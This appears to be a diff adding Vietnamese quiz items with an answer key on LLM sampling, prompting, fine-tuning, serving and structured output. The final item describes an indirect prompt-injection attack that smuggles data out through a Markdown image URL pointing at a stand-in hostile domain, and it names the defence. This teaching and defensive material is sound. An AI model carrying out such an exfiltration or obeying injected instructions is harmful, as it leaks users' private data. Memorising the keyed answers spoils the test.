@@ -30,6 +30,34 @@ Model có cross-entropy trung bình 2,0 nat mỗi token. Perplexity là bao nhi�
 - Khoảng 0,14: xác suất trung bình của token đúng :: e^−2 là trung bình nhân của xác suất, tức nghịch đảo của perplexity.
 > Không so perplexity giữa hai model khác tokenizer, vì đơn vị "token" khác nhau.
 
+## llm-021 | temp-compute
+Hai token có logit 2 và 1. Xác suất token đầu ở T = 1 là 0,73. Ở T = 0,5 là?
++ 0,88 :: softmax([4, 2]) = 1/(1 + e^−2) ≈ 0,881.
+- 0,62 :: Đó là T = 2.
+- 0,73 :: T có ảnh hưởng, trừ khi các logit bằng nhau.
+- 1,00 :: Chỉ khi T → 0.
+
+## llm-022 | beam
+Vì sao beam search ít dùng cho chat, dù cho xác suất chuỗi cao hơn?
++ Văn bản xác suất cao nhất thường nhạt và lặp :: Holtzman et al. (2020). Beam hợp với dịch máy, nơi đáp án khá xác định. Beam cũng tốn KV cache gấp số beam.
+- Beam search cho kết quả khác nhau ở mỗi lần chạy lại :: Beam search là deterministic.
+- Beam search chỉ chạy được với model encoder–decoder :: Chạy được với decoder-only.
+- Beam search không cho phép dừng ở token kết thúc câu :: Có xử lý EOS bình thường.
+
+## llm-023 | rep-penalty
+`frequency_penalty` và `presence_penalty` khác nhau thế nào?
++ Frequency trừ theo số lần đã xuất hiện, presence trừ một mức cố định :: Cả hai trừ vào logit trước softmax. Dùng cho trích xuất JSON thì dễ làm hỏng vì phải lặp khoá.
+- Presence trừ theo số lần đã xuất hiện, frequency trừ một mức cố định :: Đảo ngược.
+- Frequency áp cho prompt, presence áp cho phần đang sinh ra :: Cả hai dựa trên token đã sinh (tuỳ API).
+- Frequency giảm temperature, presence giảm giá trị top-p :: Không tác động tới hai tham số đó.
+
+## llm-024 | logprobs
+Dùng LLM làm classifier và muốn có độ tin cậy. Cách nào đáng tin hơn?
++ Đọc logprob của token nhãn rồi calibrate trên validation :: Mỗi nhãn nên là một token khác nhau. Logprob thô thường quá tự tin.
+- Hỏi model "bạn chắc bao nhiêu phần trăm?" trong cùng prompt :: Con số tự báo cáo thường không khớp thực tế.
+- Đếm số từ trong câu trả lời, càng dài thì càng chắc chắn :: Độ dài không liên quan.
+- Đặt temperature thật cao rồi xem model có đổi ý hay không :: Chạy nhiều lần có ích (self-consistency), nhưng T quá cao chỉ thêm nhiễu.
+
 # Prompt và context
 
 ## llm-004 | context-window
@@ -68,6 +96,34 @@ System prompt khác user message ở điểm nào?
 - Các lớp giữa của transformer không học được gì khi model có quá nhiều tham số :: Không liên quan tới độ sâu mạng.
 - Token ở giữa câu bị tokenizer bỏ mất :: Tokenizer không bỏ token.
 
+## llm-025 | token-estimate
+Quy đổi nhanh: 1.000 token tiếng Anh khoảng bao nhiêu từ?
++ Khoảng 750 từ :: Khoảng 4 ký tự mỗi token. Tiếng Việt, code hoặc JSON tốn nhiều token hơn với cùng nội dung.
+- Khoảng 1.000 từ :: Chỉ đúng nếu mỗi từ là một token.
+- Khoảng 4.000 từ :: Nhầm ký tự với từ.
+- Khoảng 250 từ :: Quá thấp với tiếng Anh thông thường.
+
+## llm-026 | cot
+Chain-of-thought giúp ích nhiều nhất và ít nhất ở loại task nào?
++ Nhiều ở bài nhiều bước suy luận, ít ở tra cứu hay phân loại đơn giản :: Đổi lại nhiều token hơn và chậm hơn. Model reasoning đã làm sẵn việc này.
+- Nhiều ở phân loại một bước, ít ở bài toán cần nhiều phép tính :: Ngược lại.
+- Nhiều như nhau ở mọi task, nên luôn luôn phải bật lên :: Tốn kém vô ích ở task đơn giản.
+- Chỉ có ích khi model được fine-tune riêng cho đúng task đó :: Zero-shot CoT hoạt động không cần fine-tune.
+
+## llm-027 | fewshot-bias
+Prompt few-shot có 4 ví dụ "tích cực" rồi 1 ví dụ "tiêu cực". Có thể gây lệch gì?
++ Nghiêng về nhãn chiếm đa số và nhãn của ví dụ cuối :: Zhao et al. (2021): majority label bias và recency bias. Nên cân bằng nhãn và xáo thứ tự.
+- Nghiêng về nhãn đứng trước trong bảng chữ cái :: Không phải hiệu ứng được ghi nhận ở đây.
+- Không lệch gì, vì LLM không bị ảnh hưởng bởi thứ tự :: Thứ tự ví dụ có thể đổi accuracy nhiều điểm.
+- Model từ chối trả lời, vì số ví dụ của các nhãn không đều :: Không từ chối.
+
+## llm-028 | delimiter
+Vì sao nên bọc tài liệu trong thẻ như `<document>…</document>` khi đưa vào prompt?
++ Model phân biệt được dữ liệu với chỉ dẫn, và dễ trích nguồn :: Giảm chứ không loại bỏ prompt injection.
+- Phần nằm trong thẻ không bị tính vào context window :: Vẫn tính, còn thêm vài token cho thẻ.
+- Thẻ XML ngăn được hoàn toàn mọi loại prompt injection :: Không phải ranh giới bảo mật.
+- API chỉ chấp nhận tài liệu được bọc trong thẻ XML :: Văn bản tự do.
+
 # Train và tinh chỉnh LLM
 
 ## llm-011 | rag-vs-ft
@@ -84,6 +140,34 @@ RLHF/DPO được dùng ở giai đoạn nào và để làm gì?
 - Trước pretraining, để lọc dữ liệu xấu trên web :: Lọc dữ liệu là bước khác.
 - Trong pretraining, để model học ngữ pháp nhanh hơn :: Pretraining dùng dự đoán token tiếp theo.
 - Lúc inference, để chọn câu tốt nhất trong nhiều câu :: Đó là best-of-n hoặc reranking.
+
+## llm-029 | sft-mask
+Khi SFT một chat model, phần nào của chuỗi thường được tính loss?
++ Chỉ token của câu trả lời assistant :: Token của system và user đặt nhãn −100. Nếu tính cả thì model học cách viết như người dùng.
+- Chỉ token của user, để model hiểu câu hỏi tốt hơn :: Ngược lại.
+- Tất cả, kể cả token padding ở cuối chuỗi ngắn :: Padding không bao giờ được tính.
+- Chỉ token cuối cùng của toàn bộ cuộc hội thoại :: Bỏ phí gần hết tín hiệu.
+
+## llm-030 | chat-template
+Fine-tune với chat template này nhưng serve bằng template khác. Hậu quả?
++ Chất lượng giảm âm thầm, có khi không dừng sinh :: Token đặc biệt đánh dấu lượt nói khác nhau thì model thấy input lạ. Dùng `tokenizer.apply_chat_template` ở cả hai phía.
+- Server báo lỗi, vì template được kiểm tra khi nạp model :: Không có kiểm tra tự động.
+- Không có hậu quả, vì template chỉ để con người dễ đọc :: Model chỉ nhìn thấy token.
+- Model tự chuyển sang tiếng Anh với mọi câu hỏi nhận được :: Không phải hậu quả đặc trưng.
+
+## llm-031 | dpo-data
+Dữ liệu cho DPO gồm gì, và tham số β điều khiển gì?
++ Bộ (prompt, được chọn, bị loại); β lớn thì bám sát model gốc hơn :: Cần reference model đóng băng để tính tỷ số xác suất.
+- Bộ (prompt, điểm từ 1 tới 5); β là số mức điểm được dùng :: Đó là dữ liệu cho reward model dạng regression.
+- Bộ (prompt, câu trả lời đúng); β là learning rate khởi đầu :: Đó là SFT.
+- Bộ (prompt, ba câu xếp hạng); β là số bước của thuật toán PPO :: DPO không dùng PPO.
+
+## llm-032 | moe
+Model Mixture-of-Experts 8 chuyên gia, mỗi token dùng 2. Đặc điểm khi serve?
++ Tính toán của ~2 chuyên gia, nhưng bộ nhớ phải chứa cả 8 :: Vì vậy MoE nhanh so với tổng số tham số, nhưng vẫn cần nhiều VRAM.
+- Bộ nhớ chỉ cần chứa 2 chuyên gia, 6 cái còn lại nằm trên ổ đĩa :: Token khác nhau chọn chuyên gia khác nhau nên cần đủ cả 8.
+- Tính toán của cả 8 chuyên gia rồi lấy trung bình 2 cái tốt nhất :: Router chọn trước khi tính.
+- Mỗi người dùng được gán cố định 2 chuyên gia trong cả phiên :: Chọn theo từng token, ở từng lớp.
 
 # Inference và tốc độ
 
@@ -139,6 +223,42 @@ Agent gọi LLM 10 bước, mỗi bước thêm 1.000 token vào lịch sử, pr
 - 110.000 :: Đó là nếu mọi bước đều có 11.000 token.
 > Vì vậy prompt caching, tóm tắt lịch sử và lưu kết quả dài ra file quan trọng với agent.
 
+## llm-033 | kv-size
+Model 32 lớp, 32 head K/V × 128 chiều, fp16. KV cache cho một chuỗi 4.096 token?
++ 2 GB :: 2 (K và V) × 32 lớp × 4.096 chiều × 4.096 token × 2 byte = 2,15×10⁹ byte.
+- 1 GB :: Quên nhân 2 cho cả K và V.
+- 64 MB :: Chỉ tính một lớp.
+- 16 GB :: Lớn hơn cả trọng số model 7B ở fp16.
+> Với GQA 8 head K/V, con số này giảm 4 lần còn 0,5 GB.
+
+## llm-034 | decode-bandwidth
+Model 14 GB trên GPU có băng thông bộ nhớ 1.000 GB/s. Tốc độ decode tối đa cho MỘT chuỗi khoảng?
++ Khoảng 70 token/s :: Mỗi token phải đọc hết trọng số một lần: 1.000/14 ≈ 71. Batch nhiều chuỗi thì chia sẻ được lần đọc này.
+- Khoảng 1.000 token/s :: Bỏ qua kích thước model.
+- Khoảng 14 token/s :: Nhầm GB của model thành token/s.
+- Khoảng 7 token/s :: Sai một bậc độ lớn.
+
+## llm-035 | int8-vs-awq
+GPTQ và AWQ thuộc loại quantization nào?
++ Post-training, chỉ quantize trọng số, thường 4-bit :: Dùng một tập calibration nhỏ. Activation vẫn ở fp16. Lợi ích chính là giảm bộ nhớ và băng thông.
+- Quantization-aware training, cần train lại từ đầu với int4 :: Không cần train lại.
+- Quantize chỉ KV cache, giữ nguyên trọng số ở fp16 :: Đó là KV cache quantization, một hướng khác.
+- Dynamic, tính lại thang đo của trọng số ở mỗi token sinh ra :: Trọng số được quantize sẵn một lần.
+
+## llm-036 | prefix-cache-order
+Agent có system prompt 5.000 token giống nhau, nhưng danh sách tool được sắp ngẫu nhiên mỗi lần gọi và đứng trước system prompt. Cache hit?
++ Gần 0%, vì tiền tố khác nhau ngay từ đầu :: Sắp tool theo thứ tự cố định. Cũng tránh đặt ngày giờ chính xác tới giây ở đầu prompt.
+- Gần 100%, vì system prompt vẫn giống hệt nhau :: Cache theo tiền tố, phần sau chỗ khác biệt đều hỏng.
+- Khoảng 50%, tỷ lệ với phần nội dung giống nhau :: Cache không so theo tỷ lệ giống.
+- Không áp dụng, vì tool không nằm trong prompt :: Định nghĩa tool được chèn vào prompt.
+
+## llm-037 | throughput-metrics
+Báo cáo "10.000 token/s" của một server LLM chưa đủ để kết luận gì nếu thiếu?
++ Số request đồng thời và latency của từng người dùng :: Batch 200 thì mỗi người chỉ nhận 50 token/s. Cần cả TTFT và thời gian giữa hai token (ITL) ở p95.
+- Tên ngôn ngữ lập trình được dùng để viết server đó :: Không quyết định.
+- Số tham số của model tính theo đơn vị tỷ, làm tròn lên :: Hữu ích để so sánh, nhưng không nói lên trải nghiệm.
+- Tổng số token mà model đã được pretrain trước đó :: Không liên quan tới serving.
+
 # Output có cấu trúc và bảo mật
 
 ## llm-013 | structured
@@ -155,3 +275,24 @@ Prompt injection gián tiếp (indirect) là gì?
 - Kẻ tấn công sửa system prompt trên server :: Đó là xâm nhập hệ thống thông thường.
 - Model tự viết ra prompt mới cho lần gọi sau :: Đó là meta-prompting, không phải tấn công.
 > Không có cách chặn hoàn toàn bằng prompt. Phòng thủ chính: quyền tối thiểu cho tool, xác nhận của người dùng trước hành động có hậu quả, tách dữ liệu khỏi chỉ dẫn.
+
+## llm-038 | schema-order
+Schema có field `answer` đứng trước `reasoning`. Vì sao nên đảo lại?
++ Model sinh theo thứ tự field, nên cần suy luận trước khi chốt đáp án :: Để `answer` trước thì `reasoning` chỉ là biện minh sau.
+- JSON yêu cầu các khoá phải được sắp theo bảng chữ cái :: Không có yêu cầu đó.
+- Field dài phải đứng trước để tránh bị cắt bởi max_tokens :: Ngược lại, field dài đứng trước làm tăng nguy cơ mất đáp án.
+- Pydantic chỉ validate được field đứng ở cuối cùng :: Validate mọi field.
+
+## llm-039 | constrained-risk
+Constrained decoding ép đúng schema. Rủi ro còn lại là gì?
++ JSON hợp lệ nhưng giá trị bịa, nhất là field bắt buộc mà không có dữ liệu :: Cho phép `null` hoặc giá trị "unknown" trong enum để model có lối thoát.
+- JSON vẫn có thể thiếu ngoặc đóng khi model quá phân vân :: Grammar chặn điều đó (trừ khi bị cắt bởi max_tokens).
+- Model bị thay đổi trọng số vĩnh viễn theo schema đã dùng :: Chỉ mask logit lúc sinh.
+- Mọi field kiểu số đều bị chuyển thành chuỗi ký tự :: Kiểu số được giữ đúng.
+
+## llm-040 | exfil
+Trợ lý đọc email và hiển thị được Markdown. Kẻ tấn công đánh cắp dữ liệu bằng cách nào mà người dùng không phải bấm gì?
++ Chèn chỉ dẫn để model xuất ảnh có URL chứa dữ liệu :: Trình duyệt tự tải `![](https://xấu.com/?d=...)`. Chặn bằng danh sách tên miền ảnh cho phép.
+- Chèn mã JavaScript vào email để model chạy nó trên server :: LLM không chạy JavaScript.
+- Gửi email thật dài để model tự in ra trọng số của mình :: Model không truy cập được trọng số.
+- Đặt file đính kèm trùng tên với file hệ thống của model :: Không có cơ chế đó.
